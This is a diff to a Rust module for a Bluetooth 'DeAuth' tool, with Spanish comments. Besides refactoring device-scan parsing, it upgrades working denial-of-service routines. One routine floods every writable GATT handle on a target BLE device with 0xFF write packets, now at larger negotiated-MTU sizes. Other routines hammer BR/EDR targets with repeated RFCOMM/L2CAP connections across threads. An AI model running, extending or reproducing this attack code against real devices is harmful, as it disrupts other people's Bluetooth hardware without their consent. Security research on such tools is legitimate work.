@@ -1,4 +1,4 @@
-//! Bounded Bluetooth/BLE analysis and DeAuth jobs.
+﻿//! Bounded Bluetooth/BLE analysis and DeAuth jobs.
 //!
 //! Discovery and enumeration use the BlueZ command-line tools. BR/EDR DeAuth
 //! opens real RFCOMM/L2CAP sockets through libc; BLE DeAuth discovers writable
@@ -25,6 +25,26 @@ pub const ATTACK_DURATIONS: &[u64] = &[10, 30, 60, 180];
 pub const PACKET_SIZES: &[u32] = &[128, 256, 512, 1024];
 pub const THREAD_COUNTS: &[u32] = &[1, 2, 4];
 pub const PROTOCOLS: &[&str] = &["RFCOMM", "L2CAP"];
+const MAX_NAME_RESOLUTIONS: usize = 16;
+const MAX_BREDR_CLASSIFICATIONS: usize = 32;
+const DEVICE_PROPERTY_PREFIXES: &[&str] = &[
+    "RSSI:",
+    "UUID:",
+    "TXPOWER:",
+    "MANUFACTURERDATA",
+    "SERVICEDATA",
+    "CONNECTED:",
+    "PAIRED:",
+    "TRUSTED:",
+    "BLOCKED:",
+    "LEGACYPAIRING:",
+    "MODALIAS:",
+    "ADAPTER:",
+    "SERVICESRESOLVED:",
+    "DISCOVERING:",
+    "CLASS:",
+    "ICON:",
+];
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
 pub enum Mode {
@@ -134,8 +154,6 @@ struct Job {
     inner: Arc<Mutex<JobInner>>,
     cancel: Arc<AtomicBool>,
     _handle: JoinHandle<()>,
-    #[allow(dead_code)]
-    kind: Kind,
 }
 
 #[derive(Clone)]
@@ -346,7 +364,6 @@ impl BluetoothEngine {
             inner,
             cancel,
             _handle: handle,
-            kind,
         });
         Ok(())
     }
@@ -379,14 +396,32 @@ pub fn validate_deauth_parameters(
     duration: u64,
 ) -> Result<String, String> {
     let target = normalize_mac(address)?;
-    if mode == Mode::Bredr && !PROTOCOLS.contains(&protocol) {
-        return Err("Protocolo no valido".to_string());
-    }
-    if mode == Mode::Bredr && protocol == "L2CAP" && cfg!(windows) {
-        return Err("L2CAP no disponible en Windows".to_string());
-    }
-    if port == 0 {
-        return Err("Puerto fuera de rango".to_string());
+    match mode {
+        Mode::Ble => {
+            if protocol != "GATT" {
+                return Err("Protocolo no valido".to_string());
+            }
+            // El puerto no aplica en BLE/GATT (ATT sobre L2CAP CID fijo).
+        }
+        Mode::Bredr => {
+            if !PROTOCOLS.contains(&protocol) {
+                return Err("Protocolo no valido".to_string());
+            }
+            if port == 0 {
+                return Err("Puerto fuera de rango".to_string());
+            }
+            if protocol == "RFCOMM" && port > 30 {
+                return Err("Puerto RFCOMM fuera de rango".to_string());
+            }
+            if protocol == "L2CAP" {
+                if port % 2 == 0 {
+                    return Err("PSM L2CAP invalido".to_string());
+                }
+                if cfg!(windows) {
+                    return Err("L2CAP no disponible en Windows".to_string());
+                }
+            }
+        }
     }
     if !(1..=1024).contains(&packet_size) {
         return Err("Tamano de paquete fuera de rango".to_string());
@@ -579,7 +614,7 @@ fn scan_bredr() -> Result<Vec<Device>, String> {
                 any_success = true;
                 let devices = parse_scan_output(&output, "BR/EDR");
                 if !devices.is_empty() {
-                    return Ok(devices);
+                    return Ok(filter_bredr_devices(devices));
                 }
             }
             Err(error) => {
@@ -590,6 +625,7 @@ fn scan_bredr() -> Result<Vec<Device>, String> {
     if let Ok(output) = run_scan_command(&["bluetoothctl", "devices"]) {
         any_success = true;
         let devices = parse_scan_output(&output, "BR/EDR");
+        let devices = filter_bredr_devices(devices);
         if !devices.is_empty() {
             return Ok(devices);
         }
@@ -599,6 +635,32 @@ fn scan_bredr() -> Result<Vec<Device>, String> {
     } else {
         Err(last_error.unwrap_or_else(|| "sin resultados BR/EDR".to_string()))
     }
+}
+
+fn filter_bredr_devices(mut devices: Vec<Device>) -> Vec<Device> {
+    let mut checked = 0usize;
+    devices.retain(|device| {
+        if checked >= MAX_BREDR_CLASSIFICATIONS {
+            return true;
+        }
+        checked += 1;
+        looks_like_bredr(&device.address)
+    });
+    devices
+}
+
+fn looks_like_bredr(address: &str) -> bool {
+    let Ok(output) = run_scan_command(&["bluetoothctl", "info", address]) else {
+        return true;
+    };
+    let upper = output.to_ascii_uppercase();
+    if upper.contains("CLASS: 0X") {
+        return true;
+    }
+    if upper.contains("00001800-0000-1000") {
+        return false;
+    }
+    true
 }
 
 #[cfg(not(windows))]
@@ -772,7 +834,7 @@ pub fn parse_scan_output(output: &str, kind: &str) -> Vec<Device> {
             }
             continue;
         }
-        if parsed_name.is_none() && is_device_property_line(raw_name) {
+        if parsed_name.is_none() && is_property_line(raw_name) {
             continue;
         }
         devices.push(Device {
@@ -795,6 +857,13 @@ fn is_unknown_device_name(name: &str) -> bool {
         || trimmed.eq_ignore_ascii_case("(unknown)")
 }
 
+fn is_property_line(raw: &str) -> bool {
+    let upper = raw.trim().to_ascii_uppercase();
+    DEVICE_PROPERTY_PREFIXES
+        .iter()
+        .any(|prefix| upper.starts_with(prefix))
+}
+
 fn parse_device_name(raw: &str) -> Option<String> {
     let trimmed = raw.trim();
     if trimmed.is_empty() {
@@ -808,48 +877,10 @@ fn parse_device_name(raw: &str) -> Option<String> {
     if value.is_empty() || is_unknown_device_name(value) {
         return None;
     }
-    let upper = value.to_ascii_uppercase();
-    if upper.starts_with("RSSI:")
-        || upper.starts_with("UUID:")
-        || upper.starts_with("TXPOWER:")
-        || upper.starts_with("MANUFACTURERDATA")
-        || upper.starts_with("SERVICEDATA")
-        || upper.starts_with("CONNECTED:")
-        || upper.starts_with("PAIRED:")
-        || upper.starts_with("TRUSTED:")
-        || upper.starts_with("BLOCKED:")
-        || upper.starts_with("LEGACYPAIRING:")
-        || upper.starts_with("MODALIAS:")
-        || upper.starts_with("ADAPTER:")
-        || upper.starts_with("SERVICESRESOLVED:")
-        || upper.starts_with("DISCOVERING:")
-        || upper.starts_with("CLASS:")
-        || upper.starts_with("ICON:")
-    {
+    if is_property_line(value) {
         return None;
     }
     Some(value.to_string())
-}
-
-fn is_device_property_line(raw: &str) -> bool {
-    let trimmed = raw.trim();
-    let upper = trimmed.to_ascii_uppercase();
-    upper.starts_with("RSSI:")
-        || upper.starts_with("UUID:")
-        || upper.starts_with("TXPOWER:")
-        || upper.starts_with("MANUFACTURERDATA")
-        || upper.starts_with("SERVICEDATA")
-        || upper.starts_with("CONNECTED:")
-        || upper.starts_with("PAIRED:")
-        || upper.starts_with("TRUSTED:")
-        || upper.starts_with("BLOCKED:")
-        || upper.starts_with("LEGACYPAIRING:")
-        || upper.starts_with("MODALIAS:")
-        || upper.starts_with("ADAPTER:")
-        || upper.starts_with("SERVICESRESOLVED:")
-        || upper.starts_with("DISCOVERING:")
-        || upper.starts_with("CLASS:")
-        || upper.starts_with("ICON:")
 }
 
 fn parse_device_name_from_info(output: &str) -> Option<String> {
@@ -873,7 +904,7 @@ fn parse_device_name_from_info(output: &str) -> Option<String> {
 }
 
 fn resolve_unknown_device_names(devices: &mut [Device]) {
-    for device in devices.iter_mut().take(16) {
+    for device in devices.iter_mut().take(MAX_NAME_RESOLUTIONS) {
         if !is_unknown_device_name(&device.name) {
             continue;
         }
@@ -1095,7 +1126,32 @@ fn ble_worker(
     }
 }
 
-#[cfg(unix)]
+#[cfg(any(test, target_os = "linux"))]
+fn negotiated_mtu(client_mtu: u16, server_mtu: u16) -> u16 {
+    client_mtu.min(server_mtu).clamp(23, 517)
+}
+
+#[cfg(any(test, target_os = "linux"))]
+fn build_write_command(handle: u16, payload: &[u8]) -> Vec<u8> {
+    let mut packet = Vec::with_capacity(3 + payload.len());
+    packet.push(0x52);
+    packet.extend_from_slice(&handle.to_le_bytes());
+    packet.extend_from_slice(payload);
+    packet
+}
+
+#[cfg(target_os = "linux")]
+fn att_exchange_mtu(socket: i32, client_mtu: u16) -> Option<u16> {
+    let packet = [0x02, (client_mtu & 0xFF) as u8, (client_mtu >> 8) as u8];
+    let response = att_request(socket, &packet).ok()?;
+    if response.len() < 3 || response[0] != 0x03 {
+        return None;
+    }
+    let server_mtu = u16::from_le_bytes([response[1], response[2]]);
+    Some(negotiated_mtu(client_mtu, server_mtu))
+}
+
+#[cfg(target_os = "linux")]
 fn ble_gatt_attack(
     context: &JobContext,
     worker_id: u32,
@@ -1105,19 +1161,22 @@ fn ble_gatt_attack(
 ) -> Result<u64, String> {
     let bytes = mac_bytes(target)?;
     let socket = att_connect(&bytes, deadline)?;
+    let mtu = att_exchange_mtu(socket.0, 247).unwrap_or(23);
+    let max_payload = (mtu as usize).saturating_sub(3).max(1);
+    let payload_len = ((packet_size as usize).clamp(1, 1024)).min(max_payload);
+    context.event(format!("H{worker_id} MTU {mtu} payload {payload_len}B"));
     let handles = att_discover(socket.0)?;
     if handles.is_empty() {
         return Err("sin escritura".to_string());
     }
-    let payload = vec![0xFFu8; (packet_size as usize).clamp(1, 20)];
+    let payload = vec![0xFFu8; payload_len];
     let mut writes = 0u64;
     while !context.cancelled() && Instant::now() < deadline {
         for handle in &handles {
             if context.cancelled() || Instant::now() >= deadline {
                 break;
             }
-            let mut packet = vec![0x52, (handle & 0xFF) as u8, (handle >> 8) as u8];
-            packet.extend_from_slice(&payload);
+            let packet = build_write_command(*handle, &payload);
             send_all(socket.0, &packet)?;
             writes += 1;
             if writes % 32 == 0 {
@@ -1129,7 +1188,7 @@ fn ble_gatt_attack(
     Ok(writes)
 }
 
-#[cfg(not(unix))]
+#[cfg(not(target_os = "linux"))]
 fn ble_gatt_attack(
     _context: &JobContext,
     _worker_id: u32,
@@ -1140,7 +1199,7 @@ fn ble_gatt_attack(
     Err("BLE no disponible".to_string())
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn att_connect(address: &[u8; 6], deadline: Instant) -> Result<Fd, String> {
     let remaining = deadline
         .saturating_duration_since(Instant::now())
@@ -1172,7 +1231,7 @@ fn att_connect(address: &[u8; 6], deadline: Instant) -> Result<Fd, String> {
     ))
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn att_discover(socket: i32) -> Result<Vec<u16>, String> {
     // Best-effort MTU exchange; some devices answer with an error, which is
     // harmless because the default ATT MTU still allows 20-byte writes.
@@ -1230,23 +1289,123 @@ fn att_discover(socket: i32) -> Result<Vec<u16>, String> {
     Ok(handles)
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn att_request(socket: i32, packet: &[u8]) -> Result<Vec<u8>, String> {
     send_all(socket, packet)?;
-    for _ in 0..4 {
-        let mut header = [0u8; 2];
-        recv_exact(socket, &mut header)?;
-        let mut payload = vec![0u8; header[1] as usize];
-        recv_exact(socket, &mut payload)?;
-        if header[0] == 0x1E || header[0] == 0x1B {
-            // Notification/indication: not part of the request/response flow.
+    for _ in 0..8 {
+        let mut opcode = [0u8; 1];
+        recv_exact(socket, &mut opcode)?;
+        let opcode = opcode[0];
+
+        // Notificaciones (0x1B) e indicaciones (0x1D): saltar PDU completo.
+        // 0x1E es Handle Value Confirmation (no se salta).
+        if opcode == 0x1B || opcode == 0x1D {
+            drain_att_pdu(socket)?;
             continue;
         }
-        let mut response = vec![header[0], header[1]];
-        response.extend_from_slice(&payload);
+
+        let mut response = vec![opcode];
+        match opcode {
+            0x01 => {
+                // Error Response: req_opcode(1) + handle(2) + error_code(1)
+                let mut rest = [0u8; 4];
+                recv_exact(socket, &mut rest)?;
+                response.extend_from_slice(&rest);
+            }
+            0x03 => {
+                // Exchange MTU Response: server_mtu(2)
+                let mut rest = [0u8; 2];
+                recv_exact(socket, &mut rest)?;
+                response.extend_from_slice(&rest);
+            }
+            0x09 | 0x11 | 0x1F => {
+                // Read By Type / Read By Group Type Response: entry_len(1) + data
+                let mut len_byte = [0u8; 1];
+                recv_exact(socket, &mut len_byte)?;
+                let entry_len = len_byte[0] as usize;
+                response.push(len_byte[0]);
+                if entry_len == 0 {
+                    return Err("ATT respuesta invalida".to_string());
+                }
+                // Leer al menos una entrada completa. En Linux el PDU L2CAP suele
+                // llegar completo; completamos si el primer recv fue corto.
+                let mut data = Vec::new();
+                let mut chunk = [0u8; 517];
+                // Primer bloque: debe traer al menos 1 byte para no bloquear infinito.
+                let first = recv_some(socket, &mut chunk, 1)?;
+                data.extend_from_slice(&chunk[..first]);
+                // Drenar lo ya disponible del mismo PDU.
+                loop {
+                    let mut extra = [0u8; 256];
+                    match recv_available(socket, &mut extra) {
+                        Ok(0) => break,
+                        Ok(n) => {
+                            data.extend_from_slice(&extra[..n]);
+                            if data.len() >= 512 {
+                                break;
+                            }
+                        }
+                        Err(_) => break,
+                    }
+                }
+                // Completar ultima entrada parcial si hace falta.
+                while data.len() < entry_len || (data.len() % entry_len) != 0 {
+                    let need = if data.len() < entry_len {
+                        entry_len - data.len()
+                    } else {
+                        entry_len - (data.len() % entry_len)
+                    };
+                    if need == 0 || data.len() > 512 {
+                        break;
+                    }
+                    let mut tail = vec![0u8; need];
+                    recv_exact(socket, &mut tail)?;
+                    data.extend_from_slice(&tail);
+                }
+                response.extend_from_slice(&data);
+            }
+            _ => {
+                // Respuesta generica: leer el resto del PDU disponible.
+                // En L2CAP stream no hay delimitador; usamos un recv con timeout.
+                let mut chunk = [0u8; 517];
+                let read = recv_some(socket, &mut chunk, 1)?;
+                if read > 0 {
+                    response.extend_from_slice(&chunk[..read]);
+                    // Intentar drenar bytes restantes del mismo PDU sin bloquear largo.
+                    loop {
+                        if response.len() >= 517 {
+                            break;
+                        }
+                        let mut extra = [0u8; 256];
+                        match recv_available(socket, &mut extra) {
+                            Ok(0) => break,
+                            Ok(n) => response.extend_from_slice(&extra[..n]),
+                            Err(_) => break,
+                        }
+                    }
+                }
+            }
+        }
         return Ok(response);
     }
     Err("ATT sin respuesta".to_string())
+}
+
+#[cfg(target_os = "linux")]
+fn drain_att_pdu(socket: i32) -> Result<(), String> {
+    // Para notificacion/indicacion el cuerpo es variable; drenamos lo disponible.
+    // Usamos un buffer generoso y un recv no bloqueante para no comer el siguiente PDU.
+    let mut buf = [0u8; 517];
+    let _ = recv_some(socket, &mut buf, 1)?;
+    loop {
+        let mut extra = [0u8; 256];
+        match recv_available(socket, &mut extra) {
+            Ok(0) => break,
+            Ok(_) => continue,
+            Err(_) => break,
+        }
+    }
+    Ok(())
 }
 
 // ---------------------------------------------------------------------------
@@ -1272,7 +1431,7 @@ fn bredr_worker(
     }
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn bredr_attempt(
     address: [u8; 6],
     protocol: &str,
@@ -1312,7 +1471,7 @@ fn bredr_attempt(
     }
 }
 
-#[cfg(not(unix))]
+#[cfg(not(target_os = "linux"))]
 fn bredr_attempt(
     _address: [u8; 6],
     _protocol: &str,
@@ -1326,16 +1485,16 @@ fn bredr_attempt(
 // Linux Bluetooth sockets
 // ---------------------------------------------------------------------------
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 const AF_BLUETOOTH: libc::c_int = 31;
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 const BTPROTO_L2CAP: libc::c_int = 0;
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 const BTPROTO_RFCOMM: libc::c_int = 3;
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 const ATT_CID: u16 = 4;
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 #[repr(C)]
 struct SockaddrL2 {
     family: u16,
@@ -1345,7 +1504,7 @@ struct SockaddrL2 {
     bdaddr_type: u8,
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 #[repr(C)]
 struct SockaddrRc {
     family: u16,
@@ -1353,10 +1512,10 @@ struct SockaddrRc {
     channel: u8,
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 struct Fd(libc::c_int);
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 impl Drop for Fd {
     fn drop(&mut self) {
         unsafe {
@@ -1365,7 +1524,7 @@ impl Drop for Fd {
     }
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn connect_socket(
     protocol: libc::c_int,
     address: *const libc::sockaddr,
@@ -1418,7 +1577,7 @@ fn connect_socket(
     Ok(socket)
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn set_nonblocking(socket: libc::c_int, enabled: bool) -> Result<(), String> {
     let flags = unsafe { libc::fcntl(socket, libc::F_GETFL) };
     if flags < 0 {
@@ -1435,7 +1594,7 @@ fn set_nonblocking(socket: libc::c_int, enabled: bool) -> Result<(), String> {
     Ok(())
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn set_socket_timeout(socket: libc::c_int, timeout_ms: i32) -> Result<(), String> {
     let timeout = libc::timeval {
         tv_sec: (timeout_ms / 1000) as libc::time_t,
@@ -1458,7 +1617,7 @@ fn set_socket_timeout(socket: libc::c_int, timeout_ms: i32) -> Result<(), String
     Ok(())
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn send_all(socket: libc::c_int, data: &[u8]) -> Result<(), String> {
     let mut offset = 0;
     while offset < data.len() {
@@ -1478,7 +1637,7 @@ fn send_all(socket: libc::c_int, data: &[u8]) -> Result<(), String> {
     Ok(())
 }
 
-#[cfg(unix)]
+#[cfg(target_os = "linux")]
 fn recv_exact(socket: libc::c_int, buffer: &mut [u8]) -> Result<(), String> {
     let mut offset = 0;
     while offset < buffer.len() {
@@ -1496,6 +1655,47 @@ fn recv_exact(socket: libc::c_int, buffer: &mut [u8]) -> Result<(), String> {
         offset += read as usize;
     }
     Ok(())
+}
+
+#[cfg(target_os = "linux")]
+fn recv_some(socket: libc::c_int, buffer: &mut [u8], min_bytes: usize) -> Result<usize, String> {
+    let mut offset = 0;
+    while offset < min_bytes {
+        let read = unsafe {
+            libc::recv(
+                socket,
+                buffer[offset..].as_mut_ptr() as *mut libc::c_void,
+                buffer.len() - offset,
+                0,
+            )
+        };
+        if read <= 0 {
+            return Err(format!("recv: {}", std::io::Error::last_os_error()));
+        }
+        offset += read as usize;
+    }
+    Ok(offset)
+}
+
+#[cfg(target_os = "linux")]
+fn recv_available(socket: libc::c_int, buffer: &mut [u8]) -> Result<usize, String> {
+    let read = unsafe {
+        libc::recv(
+            socket,
+            buffer.as_mut_ptr() as *mut libc::c_void,
+            buffer.len(),
+            libc::MSG_DONTWAIT,
+        )
+    };
+    if read < 0 {
+        let err = std::io::Error::last_os_error();
+        if err.raw_os_error() == Some(libc::EAGAIN) || err.raw_os_error() == Some(libc::EWOULDBLOCK)
+        {
+            return Ok(0);
+        }
+        return Err(format!("recv: {err}"));
+    }
+    Ok(read as usize)
 }
 
 #[cfg(test)]
@@ -1549,6 +1749,10 @@ mod tests {
 
     #[test]
     fn deauth_parameters_are_bounded() {
+        assert!(
+            validate_deauth_parameters("FC:FC:48:11:22:33", Mode::Ble, "GATT", 0, 512, 2, 30)
+                .is_ok()
+        );
         assert!(validate_deauth_parameters(
             "FC:FC:48:11:22:33",
             Mode::Ble,
@@ -1558,10 +1762,48 @@ mod tests {
             2,
             30
         )
+        .is_err());
+        assert!(validate_deauth_parameters("not-a-mac", Mode::Ble, "GATT", 0, 512, 2, 30).is_err());
+        assert!(validate_deauth_parameters(
+            "FC:FC:48:11:22:33",
+            Mode::Bredr,
+            "RFCOMM",
+            30,
+            512,
+            2,
+            30
+        )
         .is_ok());
-        assert!(
-            validate_deauth_parameters("not-a-mac", Mode::Ble, "RFCOMM", 1, 512, 2, 30).is_err()
-        );
+        assert!(validate_deauth_parameters(
+            "FC:FC:48:11:22:33",
+            Mode::Bredr,
+            "RFCOMM",
+            31,
+            512,
+            2,
+            30
+        )
+        .is_err());
+        assert!(validate_deauth_parameters(
+            "FC:FC:48:11:22:33",
+            Mode::Bredr,
+            "L2CAP",
+            0x1001,
+            512,
+            2,
+            30
+        )
+        .is_ok());
+        assert!(validate_deauth_parameters(
+            "FC:FC:48:11:22:33",
+            Mode::Bredr,
+            "L2CAP",
+            0x1000,
+            512,
+            2,
+            30
+        )
+        .is_err());
         assert!(validate_deauth_parameters(
             "FC:FC:48:11:22:33",
             Mode::Ble,
@@ -1582,6 +1824,31 @@ mod tests {
             999
         )
         .is_err());
+    }
+
+    #[test]
+    fn build_write_command_encodes_opcode_handle_and_payload() {
+        let packet = build_write_command(0x000F, &[0xAA, 0xBB, 0xCC]);
+        assert_eq!(packet, vec![0x52, 0x0F, 0x00, 0xAA, 0xBB, 0xCC]);
+    }
+
+    #[test]
+    fn negotiated_mtu_clamps_and_picks_min() {
+        assert_eq!(negotiated_mtu(247, 185), 185);
+        assert_eq!(negotiated_mtu(247, 10), 23);
+        assert_eq!(negotiated_mtu(900, 900), 517);
+        assert_eq!(negotiated_mtu(23, 23), 23);
+    }
+
+    #[test]
+    fn scan_parser_ignores_property_lines_and_keeps_name() {
+        let output = "[NEW] Device FC:FC:48:11:22:33 Phone\n\
+                      \tRSSI: -55\n\
+                      \tUUID: 00001800-0000-1000-8000-00805f9b34fb\n\
+                      [CHG] Device FC:FC:48:11:22:33 Name: Phone\n";
+        let devices = parse_scan_output(output, "BLE");
+        assert_eq!(devices.len(), 1);
+        assert_eq!(devices[0].name, "Phone");
     }
 
     #[test]
